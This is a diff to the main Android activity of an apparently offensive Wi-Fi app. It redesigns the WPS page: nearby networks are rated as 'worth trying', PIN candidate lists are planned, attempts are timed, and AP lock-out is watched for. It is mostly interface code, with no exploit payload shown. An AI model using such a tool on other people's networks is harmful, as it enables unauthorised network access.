-            else startWps();
-        });
-        LinearLayout.LayoutParams startLp = new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 2f);
-        startLp.rightMargin = px(10);
-        mainActRow.addView(wpsStartBtn, startLp);
+        /* ================= F. 动作卡 ================= */
+        LinearLayout opCard = AmberTheme.card(this, dp, R);
+        LinearLayout actRow = new LinearLayout(this);
+        actRow.setOrientation(LinearLayout.HORIZONTAL);
 
-        wpsStopBtn = btnSecondary(L.s("停止", "Stop"));
-        wpsStopBtn.setMinHeight(px(46));
-        wpsStopBtn.setMinimumHeight(px(46));
-        wpsStopBtn.setPadding(px(14), px(10), px(14), px(10));
-        wpsStopBtn.setEnabled(false);
+        wpsStartBtn = AmberTheme.action(this, dp, L.s("开始尝试", "Start"),
+                AmberTheme.BTN_PRIMARY);
+        wpsStartBtn.setOnClickListener(v -> startWps());
+        actRow.addView(wpsStartBtn, gapWeight(10));
+
+        wpsStopBtn = AmberTheme.action(this, dp, L.s("停止", "Stop"),
+                AmberTheme.BTN_NEUTRAL);
         wpsStopBtn.setOnClickListener(v -> stopWps());
-        mainActRow.addView(wpsStopBtn, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        opCard.addView(mainActRow);
+        actRow.addView(wpsStopBtn, gapWeight(0));
+        opCard.addView(actRow);
 
-        // 断点状态栏：内凹质感徽标栏（不再直接裸排两行散乱文本）
-        LinearLayout resumeBox = new LinearLayout(this);
-        resumeBox.setOrientation(LinearLayout.VERTICAL);
-        resumeBox.setBackground(roundBgStatic(AmberTheme.SUNKEN, AmberTheme.RADIUS_CHIP));
-        resumeBox.setPadding(px(10), px(8), px(10), px(8));
-        wpsResumeLine = new TextView(this);
-        wpsResumeLine.setTextSize(FS_TINY);
-        wpsResumeLine.setTextColor(AmberTheme.TEXT_DIM);
-        wpsResumeLine.setLineSpacing(px(2), 1.05f);
-        wpsResumeLine.setTypeface(android.graphics.Typeface.MONOSPACE);
-        resumeBox.addView(wpsResumeLine);
-        LinearLayout.LayoutParams rblp = new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-        rblp.topMargin = px(10);
-        opCard.addView(resumeBox, rblp);
+        /* 引擎状态压成一行：接管是必需的（系统 supplicant 被裁剪），
+         * 所以不把它做成需要用户理解的开关，只在必要时出现「恢复网络」。 */
+        wpsEngineLine = new TextView(this);
+        wpsEngineLine.setTextSize(AmberTheme.FS_MICRO);
+        wpsEngineLine.setTextColor(AmberTheme.TEXT_FAINT);
+        wpsEngineLine.setLineSpacing(px(3), 1f);
+        opCard.addView(wpsEngineLine, topGap(8));
 
-        // 次级入口：历史任务 / 命中证据 / 重置进度（紧凑单行，内边距收敛，杜绝双行折字）
-        LinearLayout sub = new LinearLayout(this);
-        sub.setOrientation(LinearLayout.HORIZONTAL);
-        sub.setGravity(android.view.Gravity.CENTER_VERTICAL);
+        wpsTakeoverRestoreBtn = btnSecondary(L.s("恢复网络（异常兜底）", "Restore network"));
+        wpsTakeoverRestoreBtn.setTextSize(FS_TINY);
+        wpsTakeoverRestoreBtn.setOnClickListener(v -> onForceRestoreNetwork());
+        wpsTakeoverRestoreBtn.setVisibility(View.GONE);
+        opCard.addView(wpsTakeoverRestoreBtn, topGap(8));
 
-        wpsHistoryBtn = btnSecondary(L.s("历史任务", "History"));
-        wpsHistoryBtn.setSingleLine(true);
+        LinearLayout subRow = new LinearLayout(this);
+        subRow.setOrientation(LinearLayout.HORIZONTAL);
+        wpsHistoryBtn = btnSecondary(L.s("记录", "History"));
         wpsHistoryBtn.setTextSize(FS_TINY);
-        wpsHistoryBtn.setPadding(px(6), px(8), px(6), px(8));
         wpsHistoryBtn.setOnClickListener(v -> showWpsHistoryDialog());
-        LinearLayout.LayoutParams hlp = new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        hlp.rightMargin = px(8);
-        sub.addView(wpsHistoryBtn, hlp);
-
-        wpsEvidenceBtn = btnSecondary(L.s("命中证据", "Evidence"));
-        wpsEvidenceBtn.setSingleLine(true);
+        subRow.addView(wpsHistoryBtn, gapWeight(8));
+        wpsEvidenceBtn = btnSecondary(L.s("证据", "Evidence"));
         wpsEvidenceBtn.setTextSize(FS_TINY);
-        wpsEvidenceBtn.setPadding(px(6), px(8), px(6), px(8));
         wpsEvidenceBtn.setOnClickListener(v -> showWpsEvidenceDialog());
-        LinearLayout.LayoutParams elp = new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        elp.rightMargin = px(8);
-        sub.addView(wpsEvidenceBtn, elp);
+        subRow.addView(wpsEvidenceBtn, gapWeight(0));
+        opCard.addView(subRow, topGap(8));
 
-        Button resetBtn = btnSecondary(L.s("重置进度", "Reset"));
-        resetBtn.setSingleLine(true);
-        resetBtn.setTextSize(FS_TINY);
-        resetBtn.setPadding(px(6), px(8), px(6), px(8));
-        resetBtn.setOnClickListener(v -> confirmResetWps());
-        LinearLayout.LayoutParams rstLp = new LinearLayout.LayoutParams(
-                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        rstLp.rightMargin = px(8);
-        sub.addView(resetBtn, rstLp);
-
-        /* 2026-12-03 真机视觉修正：环境检查原本独占整行，
-         * 与上面三等分的「历史任务/命中证据/重置进度」不协调，
-         * 也让操作卡多出一行高度。改为并入同一行四等分。
-         * 四个键都是次级操作，权重相同才符合「同级同形」的视觉语义。 */
-        Button envBtn = btnSecondary(L.s("环境检查", "Check env"));
-        envBtn.setSingleLine(true);
-        envBtn.setTextSize(FS_TINY);
-        envBtn.setPadding(px(6), px(8), px(6), px(8));
-        envBtn.setOnClickListener(v -> {
-            try {
-                io.github.wlmosv_png.wpaforge.wps.WpsHelper.resetSockProbe();
-            } catch (Throwable ignored) {
-            }
-            wpsLog(L.s("[环境] 重新检测…", "[env] re-checking..."));
-            runWpsEnvCheck();
-        });
-        sub.addView(envBtn, new LinearLayout.LayoutParams(
-                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-
-        LinearLayout.LayoutParams subLp = new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-        subLp.topMargin = px(10);
-        opCard.addView(sub, subLp);
-
-        refreshWpsButtons();
         pageWps.addView(opCard, sectionGap());
 
-        // ============ F. 执行与进度卡（清晰的结论头 + 等宽事实度量） ============
-        pageWps.addView(sectionLabel(L.s("任务与结果", "Task & result")));
-        LinearLayout progCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        progCard.setPadding(px(14), px(12), px(14), px(12));
+        /* ================= G. 进度卡 ================= */
+        LinearLayout progCard = AmberTheme.card(this, dp, R);
 
         wpsStatusLine = new TextView(this);
-        wpsStatusLine.setTextSize(AmberTheme.FS_BODY);
+        wpsStatusLine.setTextSize(AmberTheme.FS_STATE);
         wpsStatusLine.setTextColor(TEXT);
-        wpsStatusLine.setTypeface(android.graphics.Typeface.create("sans-serif-medium",
-                android.graphics.Typeface.NORMAL));
+        wpsStatusLine.setTypeface(Typeface.create("sans-serif-medium", Typeface.NORMAL));
         wpsStatusLine.setLineSpacing(px(3), 1f);
         progCard.addView(wpsStatusLine);
 
-        // 进度与度量数据排版
+        wpsProgressBar = new android.widget.ProgressBar(this, null,
+                android.R.attr.progressBarStyleHorizontal);
+        wpsProgressBar.setMax(1000);
+        wpsProgressBar.setProgress(0);
+        wpsProgressBar.setProgressTintList(
+                android.content.res.ColorStateList.valueOf(ACCENT));
+        wpsProgressBar.setProgressBackgroundTintList(
+                android.content.res.ColorStateList.valueOf(AmberTheme.CARD_3));
+        wpsProgressBar.setVisibility(View.GONE);
+        progCard.addView(wpsProgressBar, topGap(10));
+
         wpsProgressLine = new TextView(this);
         wpsProgressLine.setTextSize(FS_TINY);
         wpsProgressLine.setTextColor(AmberTheme.TEXT_DIM);
-        wpsProgressLine.setTypeface(android.graphics.Typeface.MONOSPACE);
-        wpsProgressLine.setLineSpacing(px(3), 1f);
-        wpsProgressLine.setPadding(px(2), px(6), px(2), px(2));
-        progCard.addView(wpsProgressLine);
+        wpsProgressLine.setTypeface(Typeface.MONOSPACE);
+        wpsProgressLine.setLineSpacing(px(4), 1f);
+        progCard.addView(wpsProgressLine, topGap(8));
+
         pageWps.addView(progCard, sectionGap());
 
-        // ============ G. 运行记录（嵌入式 Linux 终端控制台，消除测量膨胀与空白） ============
-        pageWps.addView(sectionLabel(L.s("运行记录", "Run log")));
-        LinearLayout logCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        logCard.setPadding(px(12), px(10), px(12), px(10));
+        /* ================= H. 协议卡 =================
+         *
+         * 系统 supplicant 的 logcat 里 0 条 WPS 日志，所以「走到哪一步」
+         * 以前全靠猜。接管模式有完整 -dd 日志，这里把**协议级事实**摆出来：
+         * M2D 收到没有、E-Hash1/2 校验结果、EAP 是否失败。
+         * 等宽、暗底 —— 像仪表盘，不像一段散文。 */
+        LinearLayout protoCard = AmberTheme.card(this, dp, R);
 
-        // 终端顶栏：单行控制台标签 + 右侧小巧清空按钮
-        LinearLayout termHeader = new LinearLayout(this);
-        termHeader.setOrientation(LinearLayout.HORIZONTAL);
-        termHeader.setGravity(android.view.Gravity.CENTER_VERTICAL);
+        LinearLayout protoHead = new LinearLayout(this);
+        protoHead.setOrientation(LinearLayout.HORIZONTAL);
+        protoHead.setGravity(Gravity.CENTER_VERTICAL);
+        TextView protoLabel = new TextView(this);
+        protoLabel.setText(L.s("协议", "PROTOCOL"));
+        protoLabel.setTextSize(AmberTheme.FS_MICRO);
+        protoLabel.setTextColor(AmberTheme.TEXT_FAINT);
+        protoLabel.setLetterSpacing(0.12f);
+        protoHead.addView(protoLabel, new LinearLayout.LayoutParams(
+                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        wpsProtoBadge = new TextView(this);
+        wpsProtoBadge.setTextSize(AmberTheme.FS_MICRO);
+        wpsProtoBadge.setPadding(px(8), px(2), px(8), px(2));
+        wpsProtoBadge.setBackground(roundBg(AmberTheme.CARD_3, AmberTheme.RADIUS_CHIP));
+        wpsProtoBadge.setTextColor(AmberTheme.TEXT_DIM);
+        protoHead.addView(wpsProtoBadge);
+        protoCard.addView(protoHead);
 
-        TextView termTag = new TextView(this);
-        termTag.setText(L.s("● wpa_supplicant 终端控制台", "● wpa_supplicant terminal"));
-        termTag.setTextSize(FS_TINY);
-        termTag.setTextColor(ACCENT);
-        termTag.setSingleLine(true);
-        termTag.setTypeface(android.graphics.Typeface.MONOSPACE);
-        LinearLayout.LayoutParams tagLp = new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        tagLp.rightMargin = px(8);
-        termHeader.addView(termTag, tagLp);
+        wpsProtoView = new TextView(this);
+        wpsProtoView.setTextSize(FS_TINY);
+        wpsProtoView.setTypeface(Typeface.MONOSPACE);
+        wpsProtoView.setTextColor(AmberTheme.TERM_FG);
+        wpsProtoView.setLineSpacing(px(5), 1f);
+        wpsProtoView.setPadding(px(12), px(9), px(12), px(9));
+        wpsProtoView.setBackground(roundBgStatic(AmberTheme.SUNKEN, AmberTheme.RADIUS_CHIP));
+        wpsProtoView.setText(L.s("等待任务…", "waiting…"));
+        protoCard.addView(wpsProtoView, topGap(8));
 
-        /* 2026-12-03：日志区「清空」原本是页内唯一自造按钮（new Button + 手写参数）。
-         * 改为与其余按钮同源的 AmberTheme.action（BTN_SECONDARY），
-         * 只保留「小一号」的排版差异（FS_TINY + 紧凑内边距），
-         * 那是日志标题行的高度约束，不是按钮质感差异。 */
-        Button clearLogBtn = AmberTheme.action(this, dp, L.s("清空", "Clear"),
-                AmberTheme.BTN_SECONDARY);
-        clearLogBtn.setTextSize(FS_TINY);
-        clearLogBtn.setSingleLine(true);
-        clearLogBtn.setPadding(px(12), px(4), px(12), px(4));
-        clearLogBtn.setOnClickListener(v -> {
-            wpsLogMgr.clear();
-            if (wpsLogView != null) {
-                wpsLogView.setText(L.s("[*] 控制台日志已清空\n", "[*] Console log cleared\n"));
-            }
-        });
-        termHeader.addView(clearLogBtn, new LinearLayout.LayoutParams(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT));
-        logCard.addView(termHeader);
+        pageWps.addView(protoCard, sectionGap());
 
-        // 嵌入式终端滚动窗（固定高度 220dp，黑色底色，手势拦截）
+        /* ================= I. 日志（折叠 + 级别筛选） ================= */
+        wpsLogHeader = new LinearLayout(this);
+        wpsLogHeader.setOrientation(LinearLayout.HORIZONTAL);
+        wpsLogHeader.setGravity(Gravity.CENTER_VERTICAL);
+        wpsLogHeader.setPadding(px(4), px(8), px(4), px(8));
+        wpsLogChevron = new ImageView(this);
+        wpsLogChevron.setImageDrawable(new io.github.wlmosv_png.wpaforge.ui.StatusIcons(
+                io.github.wlmosv_png.wpaforge.ui.StatusIcons.Kind.CHEVRON_RIGHT, ACCENT));
+        wpsLogHeader.addView(wpsLogChevron, new LinearLayout.LayoutParams(
+                Math.round(13 * dp), Math.round(26 * dp)));
+        TextView logTitle = new TextView(this);
+        logTitle.setText(L.s("运行日志", "LOG"));
+        logTitle.setTextSize(AmberTheme.FS_SMALL);
+        logTitle.setTextColor(TEXT_DIM);
+        logTitle.setLetterSpacing(0.04f);
+        logTitle.setSingleLine(true);
+        LinearLayout.LayoutParams logTitleLp = new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+        logTitleLp.leftMargin = px(6);
+        logTitleLp.rightMargin = px(8);
+        wpsLogHeader.addView(logTitle, logTitleLp);
+
+        wpsLogCount = new TextView(this);
+        wpsLogCount.setTextSize(AmberTheme.FS_SMALL);
+        wpsLogCount.setTextColor(AmberTheme.TEXT_FAINT);
+        wpsLogCount.setSingleLine(true);
+        wpsLogHeader.addView(wpsLogCount);
+        View logSpacer = new View(this);
+        wpsLogHeader.addView(logSpacer, new LinearLayout.LayoutParams(0, 1, 1f));
+
+        wpsLogChipKey = makeFlowChip(L.s("关键", "Key"), null);
+        wpsLogChipKey.setOnClickListener(v -> setWpsLogLevel(
+                io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.INFO));
+        wpsLogHeader.addView(wpsLogChipKey);
+        wpsLogChipIssue = makeFlowChip(L.s("问题", "Issues"), null);
+        wpsLogChipIssue.setOnClickListener(v -> setWpsLogLevel(
+                io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.WARN));
+        wpsLogHeader.addView(wpsLogChipIssue);
+        wpsLogChipAll = makeFlowChip(L.s("全部", "All"), null);
+        wpsLogChipAll.setOnClickListener(v -> setWpsLogLevel(
+                io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.DEBUG));
+        wpsLogHeader.addView(wpsLogChipAll);
+        wpsLogHeader.setOnClickListener(v -> toggleWpsLog());
+        pageWps.addView(wpsLogHeader);
+
+        wpsLogCard = AmberTheme.card(this, dp, R);
+        wpsLogCard.setPadding(px(10), px(8), px(10), px(8));
         wpsLogScroll = new android.widget.ScrollView(this);
-        wpsLogScroll.setBackground(roundBgStatic(AmberTheme.SUNKEN, AmberTheme.RADIUS_CARD));
-        wpsLogScroll.setPadding(px(10), px(8), px(10), px(8));
-        wpsLogScroll.setFillViewport(true);
-        wpsLogScroll.setVerticalScrollBarEnabled(true);
-        wpsLogScroll.setScrollBarStyle(android.view.View.SCROLLBARS_INSIDE_INSET);
+        wpsLogScroll.setVisibility(View.GONE);
         wpsLogScroll.setOnTouchListener((v, e) -> {
             if (e.getAction() == android.view.MotionEvent.ACTION_DOWN) {
                 v.getParent().requestDisallowInterceptTouchEvent(true);
@@ -2267,43 +2281,587 @@ public class MainActivity extends Activity {
             }
             return false;
         });
-
         wpsLogView = new TextView(this);
         wpsLogView.setTextSize(FS_TINY);
-        wpsLogView.setTextColor(AmberTheme.OK); // 终端复古绿
-        wpsLogView.setTypeface(android.graphics.Typeface.MONOSPACE);
+        wpsLogView.setTypeface(Typeface.MONOSPACE);
+        wpsLogView.setTextColor(AmberTheme.TERM_FG);
         wpsLogView.setLineSpacing(px(3), 1f);
         wpsLogView.setTextIsSelectable(true);
-        wpsLogView.setText(!wpsLogMgr.isEmpty() ? wpsLogMgr.snapshot()
-                : L.s("[*] WPS 控制台已就绪\n[*] 等待任务指令...\n",
-                      "[*] WPS console ready\n[*] Waiting for task commands...\n"));
+        wpsLogView.setText(L.s("[*] 就绪\n", "[*] ready\n"));
         wpsLogScroll.addView(wpsLogView);
+        wpsLogCard.addView(wpsLogScroll, new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, px(200)));
+        wpsLogCard.setVisibility(View.GONE);
+        pageWps.addView(wpsLogCard);
 
-        LinearLayout.LayoutParams scrollLp = new LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, px(220));
-        scrollLp.topMargin = px(6);
-        logCard.addView(wpsLogScroll, scrollLp);
-        pageWps.addView(logCard, sectionGap());
-
+        /* ================= 初始化 ================= */
+        refreshWpsButtons();
         refreshWpsProgress();
-        /* 2026-12-03：进页先做运行环境检查。
-         * WPS 走 supplicant 控制口，门槛与「破解」的 cmd wifi 不同 ——
-         * 不能一刀切要求 Android 11，也不能不检查就直接跑。
-         * 检查结果写进日志区，失败时明确说清是 root / socket / 回话 哪一项。 */
+        renderWpsPlanCard();
+        renderWpsSummary();
+        renderWpsEngineLine();
+        styleWpsLogFilter();
+        refreshWpsLogView();
         runWpsEnvCheck();
-        /* **不自动扫描**（2026-12-05 产品决策，替换 2026-11-08 的自动扫描）。
-         *
-         * 旧实现在这里无条件 doWpsScan()，用户一进 WPS 页就发起一轮主动扫描。
-         * 问题有三：
-         *   ① 用户可能只是想看统计/历史，却被强制等待 14 秒；
-         *   ② 扫描要走 root 通道读 supplicant，无谓触发有副作用风险；
-         *   ③ 与「用户主动发起操作」的产品原则相悖。
-         *
-         * 现在改为：进页只做**只读环境检查**（runWpsEnvCheck 不扫描），
-         * 扫描必须由用户点「扫描 AP」触发。
-         * 初始状态用 showWpsNotScanned() 明确告知「尚未扫描」。
-         */
         showWpsNotScanned();
+    }
+
+    // ================================================================ 1.9.106 新界面
+
+    /**
+     * 当前选中目标的「AP 是否接受外部 PIN」结论（单一来源）。
+     *
+     * <p>直接复用扫描阶段已经算好的 {@code wpsVerdict}（PIN_OK / NO_PIN /
+     * LOCKED / UNKNOWN）—— 那是读 WSC IE 得出的，与
+     * {@code WpsHelper.pinCapable} 同一判据。**不重新推导**，避免两套逻辑漂移。
+     */
+    private io.github.wlmosv_png.wpaforge.wps.WpsPlan.ApPin wpsApPinOf(
+            io.github.wlmosv_png.wpaforge.wps.WpsController.Target t) {
+        if (t == null) return io.github.wlmosv_png.wpaforge.wps.WpsPlan.ApPin.UNKNOWN;
+        String v = t.wpsVerdict == null ? "UNKNOWN" : t.wpsVerdict.trim();
+        if ("PIN_OK".equals(v)) return io.github.wlmosv_png.wpaforge.wps.WpsPlan.ApPin.YES;
+        if ("NO_PIN".equals(v) || "LOCKED".equals(v)) {
+            return io.github.wlmosv_png.wpaforge.wps.WpsPlan.ApPin.NO;
+        }
+        // UNKNOWN：没读到 WSC IE —— 不等于不支持
+        return io.github.wlmosv_png.wpaforge.wps.WpsPlan.ApPin.UNKNOWN;
+    }
+
+    /** 目标列表进弹窗时，选完要能自己关掉。 */
+    private io.github.wlmosv_png.wpaforge.ui.NetDialog wpsPickerDialog;
+    /** 弹窗打开期间 {@link #wpsTargetList} 指向弹窗容器，这是原容器。 */
+    private LinearLayout wpsTargetListKeep;
+
+    /**
+     * 「选择目标」弹窗。
+     *
+     * <h3>为什么把列表搬出页面</h3>
+     * 26 个 AP 铺在页面上，会把「能不能打」挤到两屏之外 —— 而后者才是用户来这页的原因。
+     * 列表属于「选择」这个动作，用弹窗承载：点开、选完、关掉。
+     *
+     * <p>行渲染**复用** {@link #renderWpsTargets()}（已通过门禁的实现），
+     * 不另写一套列表 —— 两套列表必然两种行为。
+     */
+    private void openWpsPicker() {
+        LinearLayout host = new LinearLayout(this);
+        host.setOrientation(LinearLayout.VERTICAL);
+
+        android.widget.ScrollView sc = new android.widget.ScrollView(this);
+        sc.addView(host, new ViewGroup.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
+
+        if (wpsTargetMgr.targets().isEmpty()) {
+            TextView empty = new TextView(this);
+            empty.setText(L.s("还没有扫描结果 —— 关掉这里，点「扫描」找附近的 WPS 网络。",
+                    "Nothing scanned yet - close this and tap Scan for nearby WPS networks."));
+            empty.setTextSize(AmberTheme.FS_BODY);
+            empty.setTextColor(AmberTheme.TEXT_DIM);
+            empty.setPadding(px(4), px(8), px(4), px(8));
+            host.addView(empty);
+        }
+        int worth = 0;
+        for (io.github.wlmosv_png.wpaforge.wps.WpsController.Target tg : wpsTargetMgr.targets()) {
+            io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.Capability c =
+                    wpsCapabilityOf(tg);
+            String v = c == null ? io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_UNKNOWN
+                    : c.verdict;
+            if (!io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_NO_PIN.equals(v)
+                    && !io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_LOCKED.equals(v)) {
+                worth++;
+            }
+        }
+        io.github.wlmosv_png.wpaforge.ui.NetDialog dlg =
+                new io.github.wlmosv_png.wpaforge.ui.NetDialog(this,
+                        L.s("选择目标", "Pick a target"),
+                        L.s("附近 " + wpsTargetMgr.targets().size() + " 个 WPS 网络 · 其中 "
+                                        + worth + " 个值得试（不接受的会标「不建议」）",
+                                wpsTargetMgr.targets().size() + " WPS networks nearby · "
+                                        + worth + " worth trying"));
+        dlg.addView(sc);
+        /* 弱信号的 BSSID 常常一轮扫不到，而同一 SSID 下不同 BSSID 的行为可以完全相反
+         *（实测 CMCC-6339 的 ...2b 可打、...2c 完全不响应）。手动输入留在这里，
+         * 而不是在页面上再摆一个按钮 —— 它是「选择目标」的一个特例，不是并列动作。 */
+        dlg.addItem(L.s("手动输入 BSSID…", "Enter a BSSID manually…"), nd -> showAddTargetDialog());
+        dlg.setPositive(L.s("完成", "Done"), null);
+
+        wpsTargetListKeep = wpsTargetList;
+        wpsTargetList = host;
+        wpsPickerDialog = dlg;
+        renderWpsTargets();
+        dlg.show();
+    }
+
+    /** 弹窗里选了目标：收起弹窗并把容器换回页面自己的。 */
+    private void closeWpsPicker() {
+        if (wpsTargetListKeep != null) {
+            wpsTargetList = wpsTargetListKeep;
+            wpsTargetListKeep = null;
+        }
+        if (wpsPickerDialog != null) {
+            try {
+                wpsPickerDialog.dismiss();
+            } catch (Throwable ignored) {
+            }
+            wpsPickerDialog = null;
+        }
+    }
+
+    /**
+     * 渲染「将尝试」卡（1.9.106）。
+     *
+     * <p>数据全部来自 {@link io.github.wlmosv_png.wpaforge.wps.WpsPlan#decide}，
+     * 界面只负责画。用户不需要理解策略名词，也不需要选。
+     * <p>**只有会被执行的步骤**出现在这里（拆半已从产品移除）。
+     */
+    private void renderWpsPlanCard() {
+        if (wpsPlanList == null) return;
+        final boolean zh = zhUi();
+        wpsPlanList.removeAllViews();
+
+        io.github.wlmosv_png.wpaforge.wps.WpsController.Target t = wpsTargetMgr.selected();
+        io.github.wlmosv_png.wpaforge.wps.WpsPlan.Plan plan = wpsCurrentPlan(t);
+        wpsPlanCount = plan.runnable ? plan.totalCount : 0;
+
+        if (wpsPlanTotal != null) {
+            wpsPlanTotal.setText(plan.runnable && plan.totalCount > 0
+                    ? plan.totalCount + L.s(" 次", " tries") : "");
+        }
+
+        // 没选目标：不列步骤 —— 否则「先选一个目标」和「将尝试 65 次」自相矛盾
+        if (t == null) {
+            if (wpsPlanTotal != null) wpsPlanTotal.setText("");
+            if (wpsPlanHeadline != null) {
+                wpsPlanHeadline.setText(L.s("选好目标后，这里会列出会依次尝试什么、大概要多久。",
+                        "Once a target is picked, the steps and the time estimate show up here."));
+                wpsPlanHeadline.setTextColor(AmberTheme.TEXT_FAINT);
+            }
+            if (wpsImportRow != null) wpsImportRow.setVisibility(View.GONE);
+            if (wpsImportLine != null) wpsImportLine.setVisibility(View.GONE);
+            renderWpsHero(plan, t);
+            return;
+        }
+
+        // 步骤行：序号 + 名称 + 条数 + 一行理由
+        int idx = 0;
+        for (io.github.wlmosv_png.wpaforge.wps.WpsPlan.Step st : plan.steps) {
+            LinearLayout row = new LinearLayout(this);
+            row.setOrientation(LinearLayout.HORIZONTAL);
+            row.setGravity(Gravity.CENTER_VERTICAL);
+            row.setPadding(px(2), px(6), px(2), px(6));
+
+            TextView num = new TextView(this);
+            num.setTextSize(AmberTheme.FS_SMALL);
+            num.setTextColor(ACCENT);
+            num.setTypeface(Typeface.MONOSPACE);
+            num.setText(String.valueOf(++idx));
+            num.setPadding(px(4), 0, px(11), 0);
+            row.addView(num);
+
+            LinearLayout col = new LinearLayout(this);
+            col.setOrientation(LinearLayout.VERTICAL);
+            TextView nm = new TextView(this);
+            nm.setText(st.label(zh));
+            nm.setTextSize(AmberTheme.FS_BODY);
+            nm.setTextColor(TEXT);
+            nm.setSingleLine(true);
+            nm.setEllipsize(TextUtils.TruncateAt.END);
+            col.addView(nm);
+            TextView why = new TextView(this);
+            why.setText(st.why(zh));
+            why.setTextSize(AmberTheme.FS_MICRO);
+            why.setTextColor(AmberTheme.TEXT_FAINT);
+            col.addView(why, topGap(2));
+            row.addView(col, new LinearLayout.LayoutParams(
+                    0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+
+            TextView est = new TextView(this);
+            est.setTextSize(AmberTheme.FS_SMALL);
+            est.setTextColor(AmberTheme.TEXT_DIM);
+            est.setTypeface(Typeface.MONOSPACE);
+            est.setText(String.valueOf(st.count));
+            row.addView(est);
+
+            wpsPlanList.addView(row);
+        }
+
+        /* 小字：时间区间 + 锁定警示。
+         * 时间必须给**区间**：单次尝试 8 秒（AP 立刻拒绝）到 30 秒（等满窗口），
+         * 报一个确定的分钟数就是撒谎。 */
+        if (wpsPlanHeadline != null) {
+            if (plan.runnable && plan.totalCount > 0) {
+                String a = io.github.wlmosv_png.wpaforge.wps.WpsPlan
+                        .humanDuration(plan.fastSeconds(), zh);
+                /* 上界用**真正在执行时使用的窗口**算，不用另一个常量 ——
+                 * 页面上写 30 秒、执行时等 30 秒必须是同一件事。 */
+                final int slowSec = (plan.totalCount * WPS_PER_TRY_SEC);
+                String b = io.github.wlmosv_png.wpaforge.wps.WpsPlan
+                        .humanDuration(slowSec, zh);
+                final boolean readable = "READABLE".equals(io.github.wlmosv_png.wpaforge.wps
+                        .WpsController.lastEvReadability());
+                wpsPlanHeadline.setText(L.s(
+                        "预计 " + a + " ~ " + b + "（单次 8~30 秒 · 窗口 "
+                                + WPS_PER_TRY_SEC + " 秒；明显无效的候选会快速跳过）。"
+                                + "连续尝试可能触发 AP 锁定，遇到会自动停。"
+                                + "\n协议消息：" + (readable ? "可读（命中可被协议验证）"
+                                : "未观测到（命中只能到「待验证」）"),
+                        "Est. " + a + " ~ " + b + " (8-30 s per try; hopeless candidates are "
+                                + "skipped fast). Repeated tries may trigger AP WPS lock-out; "
+                                + "the run stops if that happens."));
+                wpsPlanHeadline.setTextColor(AmberTheme.TEXT_FAINT);
+            } else if (!plan.runnable) {
+                wpsPlanHeadline.setText(L.s("没有可执行的步骤 —— 原因见上面的结论。",
+                        "Nothing to run - see the verdict above."));
+                wpsPlanHeadline.setTextColor(AmberTheme.WARN);
+            } else {
+                wpsPlanHeadline.setText("");
+            }
+        }
+
+        // 自定义列表入口：只在有列表或已选目标时显示（否则是噪声）
+        if (wpsImportRow != null) {
+            wpsImportRow.setVisibility(t != null ? View.VISIBLE : View.GONE);
+        }
+        if (wpsImportLine != null) {
+            wpsImportLine.setVisibility(t != null ? View.VISIBLE : View.GONE);
+        }
+
+        renderWpsHero(plan, t);
+    }
+
+    /** 计划总条数（结论带显示进度时要用）。 */
+    private int wpsPlanCount;
+
+    /**
+     * 当前目标的计划 —— **界面显示与执行用的是同一份**。
+     *
+     * <p>这一点必须单点：曾经「界面说会试 68 条、实际只跑 65 条」这种错位，
+     * 根源就是两处各自算一次候选数。
+     */
+    private io.github.wlmosv_png.wpaforge.wps.WpsPlan.Plan wpsCurrentPlan(
+            io.github.wlmosv_png.wpaforge.wps.WpsController.Target t) {
+        int vendor = 0, custom = 0, weak = 0;
+        try {
+            if (t != null) {
+                vendor = io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
+                        .candidates(0, t.bssid, getFilesDir()).size();
+                custom = io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
+                        .candidates(2, t.bssid, getFilesDir()).size();
+            }
+            weak = io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
+                    .candidates(1, "", getFilesDir()).size();
+        } catch (Throwable ignored) {
+        }
+        return io.github.wlmosv_png.wpaforge.wps.WpsPlan.decide(
+                wpsApPinOf(t), vendor, custom, weak);
+    }
+
+    /**
+     * 渲染结论带（全页最重要的一块）。
+     *
+     * <p>优先级：运行中 &gt; 没选目标 &gt; 打不了 &gt; 可打。
+     * 只回答一个问题：**现在能不能按「开始」，按了会发生什么**。
+     */
+    private void renderWpsHero(io.github.wlmosv_png.wpaforge.wps.WpsPlan.Plan plan,
+                               io.github.wlmosv_png.wpaforge.wps.WpsController.Target t) {
+        if (wpsVerdictLine == null) return;
+        final boolean zh = zhUi();
